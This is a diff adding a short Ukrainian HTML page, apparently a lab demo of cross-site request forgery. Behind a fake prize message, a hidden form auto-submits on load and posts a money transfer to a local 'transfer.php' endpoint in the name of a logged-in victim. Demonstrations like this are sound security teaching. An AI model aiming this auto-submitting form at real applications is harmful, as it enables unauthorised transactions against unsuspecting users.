@@ -1,0 +1,12 @@
+<!doctype html>
+<html lang="uk"><head><meta charset="utf-8"><title>Безкоштовний подарунок!</title></head>
+<body>
+<h1>Вітаємо! Ви виграли подарунок</h1>
+<p>Зачекайте секунду…</p>
+<!-- «Зловмисна» сторінка: приховано надсилає POST на переказ від імені жертви, яка вже увійшла в застосунок -->
+<form id="f" action="http://localhost:8081/transfer.php" method="post">
+  <input type="hidden" name="to" value="3">
+  <input type="hidden" name="amount" value="50">
+</form>
+<script>document.getElementById('f').submit();</script>
+</body></html>
